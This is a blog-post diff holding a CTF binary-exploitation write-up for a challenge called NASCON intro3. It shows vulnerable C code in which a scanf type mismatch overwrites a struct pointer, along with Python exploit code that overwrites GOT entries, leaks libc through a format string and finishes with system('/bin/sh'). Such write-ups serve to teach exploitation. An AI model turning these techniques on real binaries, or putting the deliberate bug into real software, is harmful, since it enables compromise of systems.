@@ -1,0 +1,119 @@
+---
+title: 'NASCON - INTRO3'
+date: '2026-03-05'
+tags: ['pwn', 'binary exploitation', 'ctf', 'arbitrary write', 'GOT', 'NASCON']
+draft: false
+images: []
+summary: 'the hardest of the NASCON intro trio , a struct field overlap gives a write what where , i loop it by pointing exit to main and turn free into a format string leak before ret2system'
+authors: ['default']
+---
+
+## Solution
+
+this is the final boss of my NASCON intro series . i compiled it no pie but with full stack protector
+, so smashing the stack the normal way is off the table . the whole thing is a data only attack . lets
+look at why .
+
+```c
+struct __attribute__((packed)) player {
+  char name[20];
+  char city[20];
+  int  age;        // 4 bytes
+  char *desc;      // 8 byte pointer , sits RIGHT after age
+  int  pad;
+};
+
+void get_int(const char *msg, void *pval) {
+  printf("%s", msg);
+  scanf("%ld%*c", (long*)pval);   // reads a LONG (8 bytes) into a 4 byte int
+}
+
+int main() {
+  struct player p={0};
+  get_str("Name : " , p.name , 20);
+  get_str("City : " , p.city , 20);
+  get_int("Age : ", &p.age);              // the bug
+  get_str("About : ", p.desc , 100);      // writes to wherever p.desc points
+  ...
+  free(p.desc);
+}
+```
+
+heres the juicy part . get_int is told to read into the age field , but look at the cast , it does
+scanf("%ld" , (long*)&p.age) . age is a 4 byte int , but %ld writes 8 bytes . and whats sitting right
+after age in the struct ? the desc pointer . so the top 4 bytes of our age input spill straight into
+desc . that means i fully control where desc points .
+
+and then get_str on the about field writes my input to wherever desc points . put those two together
+and i have a clean write what where . i write the target address through the age field , and the data
+through the about field .
+
+### building the write primitive
+
+i wrapped the whole dance in a little helper . the f lambda packs a valid age (1) in the low 32 bits
+and my target address in the high 32 bits , exactly matching how the overflow lands
+
+```python
+f = lambda x : (x << 32) + 1
+
+def attack_loop(address , data):
+    io.sendlineafter(b': ' , b'Shifu')   # name , filler
+    io.sendlineafter(b': ' , b'Shifu')   # city , filler
+    io.sendlineafter(b' : ' , address)   # age  -> sets desc = address
+    io.sendlineafter(b': ' , data)       # about-> write data at desc
+```
+
+### one write isnt enough , so i loop it
+
+problem , main ends in exit(0) not a return , and i only get one write per run . so i need to turn one
+write into many . i do it all through the GOT
+
+```python
+attack_loop(str(f(elf.got['free'])) , b'\xd0\x13\x40')          # fix up free first
+attack_loop(str(f(elf.got['exit'])) , p64(elf.symbols['main'])) # exit -> main , now it loops !
+attack_loop(str(f(elf.got['free'])) , p64(elf.symbols['printf'])[:3])  # free -> printf
+```
+
+once exit points at main , every iteration just restarts the menu and i get another write for free .
+and once free points at printf , that free(p.desc) at the bottom of main becomes printf(p.desc) .
+hello format string .
+
+> small war story : my first idea was to overwrite exit to main straight away , but i kept running
+> into a double free crash . turns out i had to neutralise free first and only then mess with exit .
+> ordering mattered .
+
+### leaking libc through the fake printf
+
+now that free is really printf , i feed a %45$p through a global padding buffer and read my libc leak
+back out of the banner
+
+```python
+attack_loop(str(f(elf.symbols['padding'])) , b'%45$p|')
+...
+libc_leak = int(io.recvuntil(b'|')[:-1] , 16)
+libc_base = libc_leak - libc.symbols['__libc_start_main'] - 243
+system    = libc_base + libc.symbols['system']
+```
+
+### finishing it
+
+last write . i drop /bin/sh; followed by the system address so that it lands on the free GOT slot
+(minus 8 for alignment) , and the next free call becomes system("/bin/sh")
+
+```python
+payload = b'/bin/sh;' + p64(system)
+attack_loop(str(f(elf.got['free']-8)) , payload)
+io.interactive()
+```
+
+and we are in . the whole chain was : struct overlap gives write what where -> loop it by pointing
+exit at main -> reuse free as a printf to leak libc -> point free at system and let /bin/sh ride along
+.
+
+```text
+flag : NASCON{pl4c3h0ld3r_fl4g_f0r_th3_bl0g_9z3k}
+```
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / nascon/intro3](https://github.com/HammadAhmedCheema/pwn/tree/main/nascon/intro3)
